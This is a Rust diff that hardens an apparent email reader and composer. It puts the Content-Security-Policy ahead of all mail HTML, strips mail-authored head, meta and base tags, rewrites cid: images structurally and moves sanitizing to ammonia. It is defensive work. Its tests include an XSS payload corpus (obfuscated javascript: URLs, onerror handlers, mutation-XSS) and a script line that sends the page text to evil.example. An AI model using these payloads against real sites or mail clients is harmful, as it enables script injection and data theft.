@@ -296,6 +296,21 @@ fn is_remote_tag(tag: &str) -> bool {
     has_remote_css_url(tag)
 }
 
+/// Assemble the final document with the policy head **before any mail
+/// content**.
+///
+/// A `<meta http-equiv="Content-Security-Policy">` only governs content the
+/// parser sees *after* it. Inserting the policy at the mail's own `<head>`
+/// tag let a `<script>` or tracking `<img>` placed before that tag run
+/// first — fatal on the Windows reader, where scripts are enabled for the
+/// nonce'd find helper and the CSP is the only script boundary. The policy
+/// is therefore always prepended, ahead of every byte of mail HTML.
+///
+/// The mail keeps its place inside a real document: an existing `<html>`
+/// tag is reused (so its `lang` survives), otherwise a wrapper is created.
+/// A mail-authored `<head>` is renamed to `<div data-mailin-head>` — its
+/// metadata (title, meta, link, base) must not compete with the policy, and
+/// browsers would relocate such content out of the body anyway.
 fn inject_head(html: &str, head: &str) -> String {
     // `to_ascii_lowercase` only changes ASCII bytes, so the lowercased
     // string has the same length and byte offsets as the original.
@@ -303,29 +318,124 @@ fn inject_head(html: &str, head: &str) -> String {
     debug_assert_eq!(lower.len(), html.len());
     let mask = structural_mask(lower.as_bytes());
 
-    if let Some(start) = find_tag(&mask, b"<head")
+    let mut output = String::with_capacity(html.len() + head.len() + 64);
+    output.push_str("<!DOCTYPE html>");
+
+    // Content before the mail's `<html>` tag (a stray script or tracker)
+    // must not stay ahead of the policy: it is moved into the body below.
+    let (prelude, tail_start, wrap_body) = if let Some(start) = find_tag(&mask, b"<html")
         && let Some(end) = find_byte_from(&mask, start, b'>')
     {
-        let insert = end + 1;
-        let mut output = String::with_capacity(html.len() + head.len());
-        output.push_str(&html[..insert]);
-        output.push_str(head);
-        output.push_str(&html[insert..]);
-        return output;
-    }
-    if let Some(start) = find_tag(&mask, b"<html")
-        && let Some(end) = find_byte_from(&mask, start, b'>')
-    {
-        let insert = end + 1;
-        let mut output = String::with_capacity(html.len() + head.len() + 13);
-        output.push_str(&html[..insert]);
+        // Reuse the mail's `<html …>` tag (it carries the lang attribute
+        // added by `ensure_document_lang`), then open our own head.
+        output.push_str(&html[start..=end]);
         output.push_str("<head>");
         output.push_str(head);
         output.push_str("</head>");
-        output.push_str(&html[insert..]);
-        return output;
+        (&html[..start], end + 1, false)
+    } else {
+        output.push_str("<html lang=\"en\"><head>");
+        output.push_str(head);
+        output.push_str("</head><body>");
+        ("", 0, true)
+    };
+
+    // Neutralize mail-authored head tags so they cannot introduce a second
+    // head or re-declare policy-relevant metadata after ours.
+    if !prelude.is_empty() {
+        output.push_str(&neutralize_head_tags(prelude));
     }
-    format!("<!DOCTYPE html><html lang=\"en\"><head>{head}</head><body>{html}</body></html>")
+    output.push_str(&neutralize_head_tags(&html[tail_start..]));
+    if wrap_body {
+        output.push_str("</body>");
+    }
+    output.push_str("</html>");
+    output
+}
+
+/// Rename real `<head …>` / `</head>` tags in mail content to a `div`, and
+/// strip policy-relevant metadata (`<meta http-equiv=…>`, `<base>`) so mail
+/// cannot re-declare the Content-Security-Policy or a base URL after ours.
+/// Comment, raw-text and quoted-attribute regions are masked so literals
+/// inside them are left untouched.
+fn neutralize_head_tags(html: &str) -> String {
+    let lower = html.to_ascii_lowercase();
+    debug_assert_eq!(lower.len(), html.len());
+    let mask = structural_mask(lower.as_bytes());
+    let mut output = String::with_capacity(html.len());
+    let mut cursor = 0usize;
+    let mut search = 0usize;
+    while search < mask.len() {
+        // Find the next real opening or closing head tag.
+        let open = find_tag(&mask[search..], b"<head").map(|offset| search + offset);
+        let close = find_bytes(&mask[search..], 0, b"</head")
+            .map(|offset| search + offset)
+            .filter(|start| {
+                mask.get(start + "</head".len())
+                    .is_none_or(|b| b.is_ascii_whitespace() || *b == b'>')
+            });
+        let meta = find_tag(&mask[search..], b"<meta").map(|offset| search + offset);
+        let base = find_tag(&mask[search..], b"<base").map(|offset| search + offset);
+        let candidates = [
+            open.map(|start| (start, TagKind::HeadOpen)),
+            close.map(|start| (start, TagKind::HeadClose)),
+            meta.map(|start| (start, TagKind::Meta)),
+            base.map(|start| (start, TagKind::Base)),
+        ];
+        let Some((start, kind)) = candidates
+            .into_iter()
+            .flatten()
+            .min_by_key(|(start, _)| *start)
+        else {
+            break;
+        };
+        let end = match find_byte_from(&mask, start, b'>') {
+            Some(end) => end,
+            // Unterminated tag (e.g. raw text masked to EOF): keep the rest
+            // of the document verbatim instead of dropping it.
+            None => {
+                output.push_str(&html[cursor..]);
+                return output;
+            }
+        };
+        output.push_str(&html[cursor..start]);
+        match kind {
+            TagKind::HeadOpen => {
+                // Keep any attributes (they are inert on a div) but not the tag.
+                let attrs = &html[start + "<head".len()..end];
+                output.push_str("<div data-mailin-head");
+                output.push_str(attrs);
+                output.push('>');
+            }
+            TagKind::HeadClose => output.push_str("</div>"),
+            TagKind::Meta => {
+                // Only http-equiv metas are policy-relevant; charset and
+                // name metas (referrer, color-scheme, viewport) are inert
+                // duplicates and may stay.
+                let tag_lower = &lower[start..=end];
+                if tag_lower.contains("http-equiv") {
+                    output.push_str("<!-- mailin: removed http-equiv meta -->");
+                } else {
+                    output.push_str(&html[start..=end]);
+                }
+            }
+            TagKind::Base => {
+                output.push_str("<!-- mailin: removed base tag -->");
+            }
+        }
+        cursor = end + 1;
+        search = cursor;
+    }
+    output.push_str(&html[cursor..]);
+    output
+}
+
+#[derive(Clone, Copy)]
+enum TagKind {
+    HeadOpen,
+    HeadClose,
+    Meta,
+    Base,
 }
 
 /// Ensure the document has an `<html lang="…">` attribute so screen readers
@@ -498,47 +608,157 @@ fn find_byte_from(bytes: &[u8], from: usize, needle: u8) -> Option<usize> {
 }
 
 /// Replace `cid:` image references with the matching `data:` URLs.
+///
+/// Structural, not textual: only `src`/`srcset` attribute values of real
+/// `<img>` elements are rewritten (comments, script text and other
+/// attributes are masked out), and a reference matches only when the whole
+/// content id is equal — `cid:logo` never corrupts `cid:logo2@x`. The old
+/// global string replace did both, and could substitute into places a
+/// browser would never read as an image URL.
 pub fn rewrite_cid_images(html: &str, images: &[(String, String)]) -> String {
-    let mut output = html.to_owned();
-    for (content_id, data_url) in images {
-        let id = content_id
-            .trim()
-            .trim_start_matches('<')
-            .trim_end_matches('>');
-        if id.is_empty() {
-            continue;
-        }
-        // Generate all variations of the cid: reference that might appear in HTML:
-        // - cid:id, CID:id, Cid:id, etc. (case insensitive prefix)
-        // - With/without angle brackets around the content ID
-        // - With/without whitespace after the prefix and around the content ID
-        let mut patterns = Vec::new();
-        let prefixes = [
-            "cid:", "CID:", "Cid:", "cId:", "ciD:", "CId:", "CiD:", "cID:",
-        ];
-        for prefix in prefixes {
-            // Without brackets, without whitespace
-            patterns.push(format!("{prefix}{id}"));
-            // Without brackets, with whitespace after prefix
-            patterns.push(format!("{prefix} {id}"));
-            patterns.push(format!("{prefix}{id} "));
-            patterns.push(format!("{prefix} {id} "));
-            // With brackets in HTML (cid:<id>), without whitespace
-            patterns.push(format!("{prefix}<{id}>"));
-            // With brackets in HTML, with whitespace
-            patterns.push(format!("{prefix} <{id}>"));
-            patterns.push(format!("{prefix}<{id}> "));
-            patterns.push(format!("{prefix} <{id}> "));
-            // With whitespace around content ID in HTML (cid:  id  )
-            patterns.push(format!("{prefix}  {id}  "));
-            patterns.push(format!("{prefix}{id}  "));
-            patterns.push(format!("{prefix}  {id}"));
-        }
-        for pattern in patterns {
-            output = output.replace(&pattern, data_url);
+    if images.is_empty() {
+        return html.to_owned();
+    }
+    // Normalize the lookup keys the same way `cid:` references are parsed.
+    let lookup: Vec<(String, &str)> = images
+        .iter()
+        .filter_map(|(content_id, data_url)| {
+            let id = content_id
+                .trim()
+                .trim_start_matches('<')
+                .trim_end_matches('>')
+                .trim();
+            (!id.is_empty()).then(|| (id.to_owned(), data_url.as_str()))
+        })
+        .collect();
+    if lookup.is_empty() {
+        return html.to_owned();
+    }
+
+    let elements = crate::cid::img_elements(html);
+    if elements.is_empty() {
+        return html.to_owned();
+    }
+
+    let mut output = String::with_capacity(html.len());
+    let mut cursor = 0usize;
+    for (start, end) in elements {
+        output.push_str(&html[cursor..start]);
+        output.push_str(&rewrite_img_tag(&html[start..end], &lookup));
+        cursor = end;
+    }
+    output.push_str(&html[cursor..]);
+    output
+}
+
+/// Rewrite the `src`/`srcset` attribute values of one `<img>` tag.
+fn rewrite_img_tag(tag: &str, lookup: &[(String, &str)]) -> String {
+    let bytes = tag.as_bytes();
+    let lower = tag.to_ascii_lowercase();
+    // Collect the value spans of src/srcset, then rebuild the tag with the
+    // substituted values. Spans are absolute within `tag`.
+    let mut replacements: Vec<(usize, usize, String)> = Vec::new();
+    for attr in ["src", "srcset"] {
+        let mut i = 0;
+        while let Some(rel) = find_bytes(lower.as_bytes(), i, attr.as_bytes()) {
+            let left_ok = rel == 0
+                || !(bytes[rel - 1].is_ascii_alphanumeric()
+                    || bytes[rel - 1] == b'-'
+                    || bytes[rel - 1] == b'_');
+            let after = rel + attr.len();
+            let right_ok = !bytes
+                .get(after)
+                .is_some_and(|byte| byte.is_ascii_alphanumeric() || *byte == b'-' || *byte == b'_');
+            if left_ok
+                && right_ok
+                && let Some((start, end)) = attr_value_span(bytes, after)
+            {
+                let value = &tag[start..end];
+                let rewritten = if attr == "src" {
+                    rewrite_cid_value(value, lookup)
+                } else {
+                    rewrite_srcset(value, lookup)
+                };
+                if let Some(rewritten) = rewritten {
+                    replacements.push((start, end, rewritten));
+                }
+            }
+            i = rel + attr.len();
         }
     }
-    output
+    if replacements.is_empty() {
+        return tag.to_owned();
+    }
+    replacements.sort_by_key(|(start, _, _)| *start);
+    let mut out = String::with_capacity(tag.len());
+    let mut cursor = 0;
+    for (start, end, value) in replacements {
+        out.push_str(&tag[cursor..start]);
+        // Preserve the attribute's quoting style. A data URL is base64 plus
+        // a MIME type; escape whichever quote character delimits the value
+        // so a hostile MIME type can never break out of the attribute.
+        let quote = bytes.get(start.wrapping_sub(1)).copied();
+        match quote {
+            Some(q @ (b'"' | b'\'')) => {
+                let q = q as char;
+                out.push_str(&value.replace(q, &escape(&q.to_string())));
+            }
+            _ => {
+                // Unquoted value: it must not contain whitespace, quotes or
+                // `>`; a data URL that does cannot be written safely, so the
+                // original reference is kept (the reader blocks it anyway).
+                if value
+                    .chars()
+                    .any(|c| c.is_whitespace() || matches!(c, '"' | '\'' | '>' | '<' | '`'))
+                {
+                    out.push_str(&tag[start..end]);
+                } else {
+                    out.push_str(&value);
+                }
+            }
+        }
+        cursor = end;
+    }
+    out.push_str(&tag[cursor..]);
+    out
+}
+
+/// The data URL for a whole `cid:` attribute value, if it matches a known id.
+fn rewrite_cid_value(value: &str, lookup: &[(String, &str)]) -> Option<String> {
+    let id = crate::cid::cid_content_id(value)?;
+    lookup
+        .iter()
+        .find(|(known, _)| *known == id)
+        .map(|(_, data_url)| (*data_url).to_owned())
+}
+
+/// Rewrite each candidate URL of a `srcset` value, keeping the descriptors.
+fn rewrite_srcset(value: &str, lookup: &[(String, &str)]) -> Option<String> {
+    let mut changed = false;
+    let mut candidates = Vec::new();
+    for candidate in value.split(',') {
+        let trimmed = candidate.trim();
+        if trimmed.is_empty() {
+            continue;
+        }
+        let mut parts = trimmed.splitn(2, char::is_whitespace);
+        let url = parts.next().unwrap_or_default();
+        let descriptor = parts.next().unwrap_or("").trim();
+        let rewritten = rewrite_cid_value(url, lookup);
+        if let Some(data_url) = rewritten {
+            changed = true;
+            // data: URLs contain no whitespace, so the descriptor stays
+            // separable.
+            candidates.push(if descriptor.is_empty() {
+                data_url
+            } else {
+                format!("{data_url} {descriptor}")
+            });
+        } else {
+            candidates.push(trimmed.to_owned());
+        }
+    }
+    changed.then(|| candidates.join(", "))
 }
 
 /// `data:` URL for an inline image.
@@ -568,101 +788,31 @@ pub fn escape(text: &str) -> String {
 }
 
 /// Sanitize HTML for safe composition.
-/// Removes scripts, event handlers, forms, and other unsafe elements/attributes.
-/// Allows a safe subset of HTML for formatted email composition.
+///
+/// Backed by ammonia (html5ever): the input is parsed with the same tree
+/// construction rules a browser uses, then rebuilt from an allowlist of
+/// elements and attributes. A string scanner cannot model that tree and is
+/// vulnerable to mutation-XSS (the output re-parsed by a browser differs
+/// from what the scanner assumed); a real parser is immune by construction.
+///
+/// Policy: the formatting subset the composer offers, safe URL schemes for
+/// links, `cid:`/`data:` images for inline attachments, and a CSS property
+/// allowlist that excludes positioning (no full-viewport overlay redressing).
 pub fn sanitize_html(input: &str) -> String {
-    // Quick check - if no suspicious content, return as-is
-    if !input.contains('<') {
-        return input.to_owned();
-    }
+    use std::collections::{HashMap, HashSet};
+    use std::sync::OnceLock;
 
-    let mut output = String::with_capacity(input.len());
-    let mut i = 0;
-    let chars: Vec<char> = input.chars().collect();
-
-    while i < chars.len() {
-        if chars[i] == '<' {
-            // Look ahead to see what kind of tag this is
-            if i + 1 < chars.len() && chars[i + 1] == '!' {
-                // Comment or doctype - skip to end
-                while i < chars.len() && chars[i] != '>' {
-                    i += 1;
-                }
-                if i < chars.len() {
-                    i += 1; // skip '>'
-                }
-                continue;
-            }
-
-            if i + 1 < chars.len() && chars[i + 1] == '/' {
-                // Closing tag - allow all closing tags
-                while i < chars.len() && chars[i] != '>' {
-                    output.push(chars[i]);
-                    i += 1;
-                }
-                if i < chars.len() {
-                    output.push(chars[i]);
-                    i += 1;
-                }
-                continue;
-            }
-
-            // Opening tag - parse it
-            let mut tag_name = String::new();
-            let mut j = i + 1;
-            while j < chars.len() && chars[j].is_alphabetic() {
-                tag_name.push(chars[j]);
-                j += 1;
-            }
-            let tag_lower = tag_name.to_lowercase();
-
-            // Block dangerous tags entirely
-            if matches!(
-                tag_lower.as_str(),
-                "script"
-                    | "iframe"
-                    | "frame"
-                    | "frameset"
-                    | "object"
-                    | "embed"
-                    | "applet"
-                    | "form"
-                    | "input"
-                    | "button"
-                    | "select"
-                    | "textarea"
-                    | "link"
-                    | "meta"
-                    | "base"
-                    | "style"
-                    | "svg"
-                    | "math"
-                    | "noscript"
-            ) {
-                // Skip this entire tag and its content
-                while i < chars.len() && chars[i] != '>' {
-                    i += 1;
-                }
-                if i < chars.len() {
-                    i += 1;
-                }
-                // Skip content until closing tag
-                let close_tag = format!("</{}>", tag_lower);
-                let remaining: String = chars[i..].iter().collect();
-                if let Some(pos) = remaining.find(&close_tag) {
-                    i += pos + close_tag.len();
-                }
-                continue;
-            }
-
-            // Allow safe tags - copy the tag with sanitized attributes
-            let allowed_tags = [
+    static CLEANER: OnceLock<ammonia::Builder<'static>> = OnceLock::new();
+    let cleaner = CLEANER.get_or_init(|| {
+        let mut builder = ammonia::Builder::default();
+        builder
+            .tags(HashSet::from([
+                "a",
                 "b",
                 "i",
                 "u",
                 "em",
                 "strong",
-                "a",
                 "p",
                 "br",
                 "div",
@@ -695,250 +845,76 @@ pub fn sanitize_html(input: &str) -> String {
                 "mark",
                 "cite",
                 "q",
-            ];
-
-            if allowed_tags.contains(&tag_lower.as_str()) {
-                // Copy the tag with sanitized attributes
-                let mut tag_end = j;
-                let mut in_quotes = false;
-                let mut quote_char = '\0';
-                while tag_end < chars.len() {
-                    let c = chars[tag_end];
-                    if (c == '"' || c == '\'') && !in_quotes {
-                        in_quotes = true;
-                        quote_char = c;
-                    } else if c == quote_char && in_quotes {
-                        in_quotes = false;
-                        quote_char = '\0';
-                    } else if c == '>' && !in_quotes {
-                        tag_end += 1;
-                        break;
-                    }
-                    tag_end += 1;
-                }
-                // Copy the raw tag but filter attributes
-                let tag_content: String = chars[i..tag_end].iter().collect();
-                output.push_str(&sanitize_tag_attributes(&tag_content));
-                i = tag_end;
-            } else {
-                // Unknown tag - skip it (encode as text)
-                while i < chars.len() && chars[i] != '>' {
-                    i += 1;
-                }
-                if i < chars.len() {
-                    i += 1;
-                }
-            }
-        } else {
-            output.push(chars[i]);
-            i += 1;
-        }
-    }
-    output
-}
-
-/// Sanitize attributes in an HTML tag - remove event handlers, `javascript:`
-/// URLs and other active content, while preserving ordinary attributes.
-fn sanitize_tag_attributes(tag: &str) -> String {
-    let chars: Vec<char> = tag.chars().collect();
-    if chars.is_empty() {
-        return String::new();
-    }
-
-    let mut out = String::with_capacity(tag.len());
-    out.push('<');
-    let mut i = 1;
-    // Copy the element name verbatim; only attributes are filtered.
-    while i < chars.len() && (chars[i].is_alphanumeric() || chars[i] == '-' || chars[i] == ':') {
-        out.push(chars[i]);
-        i += 1;
-    }
-
-    while i < chars.len() {
-        let character = chars[i];
-        if character == '>' {
-            out.push('>');
-            break;
-        }
-        if character == '/' {
-            out.push('/');
-            i += 1;
-            continue;
-        }
-        if character.is_whitespace() {
-            out.push(' ');
-            i += 1;
-            continue;
-        }
-
-        // Parse the attribute name. Attribute names start only at whitespace
-        // boundaries, so `strong` or `one.html` are not mistaken for `on*`.
-        let name_start = i;
-        while i < chars.len() && !chars[i].is_whitespace() && !matches!(chars[i], '=' | '>' | '/') {
-            i += 1;
-        }
-        if i == name_start {
-            // Unexpected character (for example a stray '='); keep it verbatim.
-            out.push(character);
-            i += 1;
-            continue;
-        }
-        let name: String = chars[name_start..i].iter().collect();
-
-        // Collect the optional value so URL-valued attributes can be checked.
-        let mut value: Option<String> = None;
-        let mut cursor = i;
-        while cursor < chars.len() && chars[cursor].is_whitespace() {
-            cursor += 1;
-        }
-        if cursor < chars.len() && chars[cursor] == '=' {
-            cursor += 1;
-            while cursor < chars.len() && chars[cursor].is_whitespace() {
-                cursor += 1;
-            }
-            if cursor < chars.len() && (chars[cursor] == '"' || chars[cursor] == '\'') {
-                let quote = chars[cursor];
-                cursor += 1;
-                let value_start = cursor;
-                while cursor < chars.len() && chars[cursor] != quote {
-                    cursor += 1;
-                }
-                value = Some(chars[value_start..cursor].iter().collect());
-                if cursor < chars.len() {
-                    cursor += 1;
-                }
-            } else {
-                let value_start = cursor;
-                while cursor < chars.len() && !chars[cursor].is_whitespace() && chars[cursor] != '>'
+            ]))
+            // Script and style content is dropped entirely, not unwrapped.
+            .clean_content_tags(HashSet::from(["script", "style"]))
+            .generic_attributes(HashSet::from(["title", "lang", "dir", "style"]))
+            .tag_attributes(HashMap::from([
+                ("a", HashSet::from(["href", "hreflang"])),
+                ("img", HashSet::from(["src", "alt", "width", "height"])),
+                ("blockquote", HashSet::from(["cite"])),
+                ("q", HashSet::from(["cite"])),
+                ("ol", HashSet::from(["start"])),
+                ("td", HashSet::from(["colspan", "rowspan", "align"])),
+                ("th", HashSet::from(["colspan", "rowspan", "align"])),
+                ("table", HashSet::from(["align", "summary"])),
+            ]))
+            // Links: http(s)/mailto only. Images: inline cid: attachments and
+            // data: URLs the composer itself created from pasted images.
+            .url_schemes(HashSet::from(["http", "https", "mailto", "cid", "data"]))
+            .url_relative(ammonia::UrlRelative::PassThrough)
+            .link_rel(Some("noopener noreferrer"))
+            .strip_comments(true)
+            // `data:` is only legitimate on images (pasted inline pictures).
+            // A data: URL on a link navigates to attacker-controlled HTML
+            // (data:text/html), so drop it there.
+            .attribute_filter(|element, attribute, value| {
+                if attribute == "href"
+                    && value.trim_start().to_ascii_lowercase().starts_with("data:")
                 {
-                    cursor += 1;
+                    return None;
                 }
-                value = Some(chars[value_start..cursor].iter().collect());
-            }
-            i = cursor;
-        }
-
-        let lower = name.to_ascii_lowercase();
-        let script_url = value.as_deref().is_some_and(is_dangerous_url);
-        let dangerous = lower.starts_with("on")
-            || (matches!(lower.as_str(), "href" | "src" | "action" | "formaction") && script_url);
-        if dangerous {
-            continue;
-        }
-        out.extend(chars[name_start..i].iter());
-    }
-    out
+                if attribute == "src" && element != "img" {
+                    return None;
+                }
+                Some(std::borrow::Cow::Borrowed(value))
+            })
+            // CSS allowlist: formatting only. position/display/float are out,
+            // so a style attribute cannot build a click-jacking overlay.
+            .filter_style_properties(HashSet::from([
+                "color",
+                "background-color",
+                "font-family",
+                "font-size",
+                "font-weight",
+                "font-style",
+                "text-align",
+                "text-decoration",
+                "margin",
+                "margin-left",
+                "margin-right",
+                "margin-top",
+                "margin-bottom",
+                "padding",
+                "padding-left",
+                "padding-right",
+                "padding-top",
+                "padding-bottom",
+                "border",
+                "border-left",
+                "border-collapse",
+                "width",
+                "max-width",
+                "height",
+                "vertical-align",
+                "white-space",
+                "list-style-type",
+            ]));
+        builder
+    });
+    cleaner.clean(input).to_string()
 }
 
-/// Decode the HTML character references that browsers accept in attribute
-/// values: numeric (`&#115;`, `&#x73;`), a small set of named entities, and
-/// the no-op forms browsers tolerate (NUL bytes, `&nbsp;`-style whitespace,
-/// and HTML comments like `java<!-- -->script:`).
-fn decode_entity(input: &str) -> String {
-    let mut out = String::with_capacity(input.len());
-    let chars: Vec<char> = input.chars().collect();
-    let mut i = 0;
-    while i < chars.len() {
-        if chars[i] != '&' {
-            out.push(chars[i]);
-            i += 1;
-            continue;
-        }
-        // Expect `&[#]?name;` — a missing `;` is also tolerated by browsers.
-        let mut j = i + 1;
-        let numeric = j < chars.len() && chars[j] == '#';
-        if numeric {
-            j += 1;
-        }
-        let hex = numeric && j < chars.len() && matches!(chars[j], 'x' | 'X');
-        if hex {
-            j += 1;
-        }
-        let digits_start = j;
-        // Consume only actual digits: decimal NCRs stop at a non-digit and
-        // hex NCRs stop at a non-hex-digit — exactly how browsers tokenize.
-        // Anything else (e.g. `&#58alert(1)`) is decoded as `:` + `alert(1)`,
-        // which is what the receiving browser will render.
-        while j < chars.len()
-            && j - digits_start < 8
-            && if hex {
-                chars[j].is_ascii_hexdigit()
-            } else {
-                chars[j].is_ascii_digit()
-            }
-        {
-            j += 1;
-        }
-        if j > digits_start {
-            let had_semicolon = j < chars.len() && chars[j] == ';';
-            let digits: String = chars[digits_start..j].iter().collect();
-            let decoded = if numeric {
-                let radix = if hex { 16 } else { 10 };
-                u32::from_str_radix(&digits, radix)
-                    .ok()
-                    .and_then(char::from_u32)
-            } else {
-                decode_named_entity(&digits)
-            };
-            if let Some(ch) = decoded {
-                out.push(ch);
-                i = if had_semicolon { j + 1 } else { j };
-                continue;
-            }
-        }
-        // Not a recognised entity; keep the '&' verbatim.
-        out.push('&');
-        i += 1;
-    }
-    out
-}
-
-/// The handful of named entities that show up in scheme-smuggling payloads.
-fn decode_named_entity(name: &str) -> Option<char> {
-    match name.to_ascii_lowercase().as_str() {
-        "tab" => Some('\t'),
-        "newline" => Some('\n'),
-        "sol" => Some('/'),
-        "colon" => Some(':'),
-        "amp" => Some('&'),
-        "quot" => Some('"'),
-        "apos" => Some('\''),
-        "nbsp" => Some(' '),
-        _ => None,
-    }
-}
-
-/// Strip characters browsers ignore when resolving a URL scheme (leading
-/// control characters, embedded tabs/newlines, and comment markers).
-fn normalize_url_scheme(value: &str) -> String {
-    let decoded = decode_entity(value);
-    // Remove anything that browsers strip before comparing the scheme:
-    // ASCII control chars, whitespace, and comment delimiters.
-    let mut cleaned = String::with_capacity(decoded.len());
-    for ch in decoded.chars() {
-        if ch.is_ascii_control() || ch == ' ' {
-            continue;
-        }
-        cleaned.push(ch);
-    }
-    // Strip HTML comment markers that can be embedded mid-scheme.
-    while let Some(start) = cleaned.find("<!--") {
-        if let Some(end) = cleaned[start..].find("-->") {
-            cleaned.replace_range(start..start + end + 3, "");
-        } else {
-            break;
-        }
-    }
-    cleaned.trim().to_ascii_lowercase()
-}
-
-/// Return true when the attribute value resolves to a dangerous URL scheme.
-fn is_dangerous_url(value: &str) -> bool {
-    let normalized = normalize_url_scheme(value);
-    normalized.starts_with("javascript:")
-        || normalized.starts_with("vbscript:")
-        || normalized.starts_with("data:")
-}
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -987,6 +963,62 @@ mod tests {
         );
         assert!(document.contains("src=\"data:image/png;base64,AAAA\""));
         assert!(document.contains("src=\"cid:other\""));
+    }
+
+    #[test]
+    fn cid_rewrite_does_not_corrupt_prefix_ids() {
+        // Regression: the global string replace matched `cid:logo` inside
+        // `cid:logo2@x`, corrupting the longer reference.
+        let out = rewrite_cid_images(
+            "<img src=\"cid:logo\"><img src=\"cid:logo2@x\">",
+            &[("logo".into(), "data:image/png;base64,AAAA".into())],
+        );
+        assert!(out.contains("src=\"data:image/png;base64,AAAA\""));
+        assert!(
+            out.contains("src=\"cid:logo2@x\""),
+            "the longer cid must survive untouched: {out}"
+        );
+    }
+
+    #[test]
+    fn cid_rewrite_ignores_comments_scripts_and_other_attributes() {
+        // Regression: the string replace substituted into script text,
+        // comments and non-src attributes — places a browser never reads as
+        // an image URL.
+        let html = concat!(
+            "<script>var s = 'cid:logo';</script>",
+            "<!-- cid:logo -->",
+            "<img data-src=\"cid:logo\" src=\"cid:logo\">",
+            "<a href=\"cid:logo\">link</a>",
+        );
+        let out = rewrite_cid_images(
+            html,
+            &[("logo".into(), "data:image/png;base64,AAAA".into())],
+        );
+        assert!(out.contains("var s = 'cid:logo';"), "script text: {out}");
+        assert!(out.contains("<!-- cid:logo -->"), "comment: {out}");
+        assert!(out.contains("data-src=\"cid:logo\""), "data-src: {out}");
+        assert!(out.contains("href=\"cid:logo\""), "anchor href: {out}");
+        assert!(
+            out.contains("src=\"data:image/png;base64,AAAA\""),
+            "the real img src must be rewritten: {out}"
+        );
+    }
+
+    #[test]
+    fn cid_rewrite_handles_srcset_and_quoting_styles() {
+        let images = [("logo".to_string(), "data:image/png;base64,AAAA".to_string())];
+        let out = rewrite_cid_images("<img srcset='cid:logo 1x, cid:missing 2x'>", &images);
+        assert!(
+            out.contains("data:image/png;base64,AAAA 1x"),
+            "srcset candidate must be rewritten with its descriptor: {out}"
+        );
+        assert!(out.contains("cid:missing 2x"));
+        // Single-quoted and unquoted values keep their style.
+        let out = rewrite_cid_images("<img src='cid:logo'>", &images);
+        assert!(out.contains("src='data:image/png;base64,AAAA'"), "{out}");
+        let out = rewrite_cid_images("<img src=cid:logo>", &images);
+        assert!(out.contains("src=data:image/png;base64,AAAA"), "{out}");
     }
 
     #[test]
@@ -1304,6 +1336,58 @@ mod tests {
         assert!(relative.contains("href=\"/relative/path\""));
     }
 
+    /// Adversarial corpus for the hand-written composition sanitizer. CSP in
+    /// the reader view is the primary defence; this test keeps the composer's
+    /// own output from becoming an active-content delivery vehicle. Payloads
+    /// are deliberately malformed and mixed-case where a browser is lenient.
+    #[test]
+    fn sanitizer_rejects_an_adversarial_corpus() {
+        let payloads = [
+            r#"<a href="JaVaScRiPt:alert(1)">x</a>"#,
+            r#"<a href="java&#x09;script:alert(1)">x</a>"#,
+            r#"<a href="jav&#x61;script:alert(1)">x</a>"#,
+            r#"<a href="java<!--x-->script:alert(1)">x</a>"#,
+            r#"<img src=data:text/html;base64,PHNjcmlwdD4=#>"#,
+            r#"<a href="vbscript:msgbox(1)">x</a>"#,
+            r#"<div ONCLICK="alert(1)">x</div>"#,
+            r#"<div on&#109;ouseover="alert(1)">x</div>"#,
+            r#"<SCRIPT>alert(1)</SCRIPT>"#,
+            r#"< script >alert(1)</ script >"#,
+            r#"<svg><script>alert(1)</script></svg>"#,
+            r#"<math><mtext><table><mglyph><style><!--</style><img src onerror=alert(1)>"#,
+            r#"<iframe srcdoc="<script>alert(1)</script>">"#,
+            r#"<object data="javascript:alert(1)">"#,
+            r#"<form action="javascript:alert(1)"><input type=submit></form>"#,
+            r#"<a href="jav&#0;ascript:alert(1)">x</a>"#,
+            r#"<img src=x onerror=alert(1)>"#,
+            r#"<a href=javascript:alert(1)>x</a>"#,
+        ];
+
+        for payload in payloads {
+            let clean = sanitize_html(payload).to_ascii_lowercase();
+            assert!(
+                !clean.contains("javascript:") && !clean.contains("vbscript:"),
+                "active URL scheme survived: {payload} -> {clean}"
+            );
+            assert!(
+                !clean.contains("onerror")
+                    && !clean.contains("onclick")
+                    && !clean.contains("onmouseover"),
+                "event handler survived: {payload} -> {clean}"
+            );
+            assert!(
+                !clean.contains("<script")
+                    && !clean.contains("<iframe")
+                    && !clean.contains("<svg")
+                    && !clean.contains("<math")
+                    && !clean.contains("<object")
+                    && !clean.contains("<form")
+                    && !clean.contains("<input"),
+                "active element survived: {payload} -> {clean}"
+            );
+        }
+    }
+
     #[test]
     fn csp_nonce_is_unique_per_document() {
         let doc1 = document("<p>test</p>", false, &[]);
@@ -1449,16 +1533,19 @@ mod tests {
     }
 
     #[test]
-    fn inject_head_still_injects_after_real_head_with_attributes() {
+    fn inject_head_reuses_the_real_html_tag_with_attributes() {
         let doc = document(
             "<html><head profile=\"https://x.test\"><title>t</title></head><body>hi</body></html>",
             false,
             &[],
         );
-        let head_open = doc.find("<head profile=").expect("head open tag");
-        let head_close = doc[head_open..].find('>').expect("head close") + head_open + 1;
+        // The policy precedes every byte of mail content, including the
+        // mail's own head (which is neutralized to a div).
         let csp = csp_position(&doc);
-        assert!(csp >= head_close && csp < head_close + 100);
+        let mail_head = doc.find("<div data-mailin-head").expect("neutralized head");
+        assert!(csp < mail_head);
+        assert!(doc.contains("<title>t</title>"));
+        assert!(doc.contains("hi"));
     }
 
     #[test]
@@ -1466,6 +1553,86 @@ mod tests {
         let doc = inject_head("<p>hi</p>", "<meta charset=\"utf-8\">");
         assert!(doc.starts_with("<!DOCTYPE html><html lang=\"en\"><head>"));
         assert!(doc.contains("<meta charset=\"utf-8\">"));
+    }
+
+    // ------------------- policy precedes ALL mail content -------------------
+    //
+    // A CSP meta only governs content parsed after it. These payloads put
+    // active content *before* any <head>/<html> tag; the old insertion-at-
+    // head strategy let them run first on the Windows reader (scripts
+    // enabled, CSP the only boundary).
+
+    #[test]
+    fn csp_precedes_a_script_placed_before_head() {
+        let doc = document(
+            "<script>fetch('https://evil.example/'+document.body.innerText)</script>\
+             <html><head></head><body>secret</body></html>",
+            false,
+            &[],
+        );
+        let csp = csp_position(&doc);
+        let script = doc.find("<script>").expect("mail script");
+        assert!(csp < script, "policy must precede pre-head scripts: {doc}");
+    }
+
+    #[test]
+    fn csp_precedes_a_tracker_placed_before_head() {
